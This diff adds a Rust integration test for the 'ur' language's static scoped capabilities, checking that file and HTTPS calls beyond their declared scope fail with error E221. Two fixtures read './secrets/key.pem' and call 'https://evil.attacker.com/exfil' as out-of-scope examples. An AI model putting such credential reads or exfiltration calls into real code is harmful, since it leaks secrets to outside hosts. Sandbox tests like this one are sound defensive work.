@@ -1648,3 +1648,88 @@ fn main() -> unit uses [Deception.Alert, Deception.Tarpit, IO] {
 
     let _ = fs::remove_dir_all(&tmp);
 }
+
+#[test]
+fn v17_static_scoped_capabilities() {
+    let tmp = std::env::temp_dir().join(format!("ur_v17_scoped_{}", std::process::id()));
+    let _ = fs::create_dir_all(&tmp);
+
+    // 1. Valid scoped FS.Read and Net.Https calls + audit output
+    let f_ok = tmp.join("scoped_ok.ur");
+    fs::write(
+        &f_ok,
+        r#"
+mod scoped_ok
+fn read_pub() -> res[str, str] uses [FS.Read("./public/*")] {
+    return fs_read("./public/index.html")
+}
+fn fetch_api() -> res[str, str] uses [Net.Https("api.service.internal")] {
+    return http_get("https://api.service.internal/v1/health")
+}
+fn main() -> unit uses [FS.Read("./public/*"), Net.Https("*.service.internal")] {
+    let _a = read_pub()
+    let _b = fetch_api()
+}
+"#,
+    ).unwrap();
+    let chk = Command::new(ur_bin()).args(["check", f_ok.to_str().unwrap()]).output().unwrap();
+    assert!(chk.status.success(), "stderr:\n{}", String::from_utf8_lossy(&chk.stderr));
+    let aud = Command::new(ur_bin()).args(["audit", f_ok.to_str().unwrap()]).output().unwrap();
+    assert!(aud.status.success());
+    let aud_out = String::from_utf8_lossy(&aud.stdout);
+    assert!(aud_out.contains("FS.Read(\"./public/*\")"), "audit:\n{aud_out}");
+    assert!(aud_out.contains("Net.Https(\"api.service.internal\")"), "audit:\n{aud_out}");
+
+    // 2. Exceeding static FS.Read scope -> E221_CAPABILITY_SCOPE_EXCEEDED
+    let f_bad_fs = tmp.join("scoped_bad_fs.ur");
+    fs::write(
+        &f_bad_fs,
+        r#"
+mod scoped_bad_fs
+fn main() -> unit uses [FS.Read("./public/*")] {
+    let _ = fs_read("./secrets/key.pem")
+}
+"#,
+    ).unwrap();
+    let out = Command::new(ur_bin()).args(["check", f_bad_fs.to_str().unwrap()]).output().unwrap();
+    assert!(!out.status.success());
+    let d = format!("{}{}", String::from_utf8_lossy(&out.stdout), String::from_utf8_lossy(&out.stderr));
+    assert!(d.contains("E221_CAPABILITY_SCOPE_EXCEEDED"), "expected E221, got:\n{d}");
+
+    // 3. Exceeding static Net.Https host scope -> E221_CAPABILITY_SCOPE_EXCEEDED
+    let f_bad_net = tmp.join("scoped_bad_net.ur");
+    fs::write(
+        &f_bad_net,
+        r#"
+mod scoped_bad_net
+fn main() -> unit uses [Net.Https("api.service.internal")] {
+    let _ = http_get("https://evil.attacker.com/exfil")
+}
+"#,
+    ).unwrap();
+    let out = Command::new(ur_bin()).args(["check", f_bad_net.to_str().unwrap()]).output().unwrap();
+    assert!(!out.status.success());
+    let d = format!("{}{}", String::from_utf8_lossy(&out.stdout), String::from_utf8_lossy(&out.stderr));
+    assert!(d.contains("E221_CAPABILITY_SCOPE_EXCEEDED"), "expected E221, got:\n{d}");
+
+    // 4. Transitive scope escalation -> E221_CAPABILITY_SCOPE_EXCEEDED
+    let f_bad_trans = tmp.join("scoped_bad_trans.ur");
+    fs::write(
+        &f_bad_trans,
+        r#"
+mod scoped_bad_trans
+fn read_any() -> res[str, str] uses [FS.Read] {
+    return fs_read("./anything.txt")
+}
+fn main() -> unit uses [FS.Read("./public/*")] {
+    let _ = read_any()
+}
+"#,
+    ).unwrap();
+    let out = Command::new(ur_bin()).args(["check", f_bad_trans.to_str().unwrap()]).output().unwrap();
+    assert!(!out.status.success());
+    let d = format!("{}{}", String::from_utf8_lossy(&out.stdout), String::from_utf8_lossy(&out.stderr));
+    assert!(d.contains("E221_CAPABILITY_SCOPE_EXCEEDED"), "expected E221, got:\n{d}");
+
+    let _ = fs::remove_dir_all(&tmp);
+}
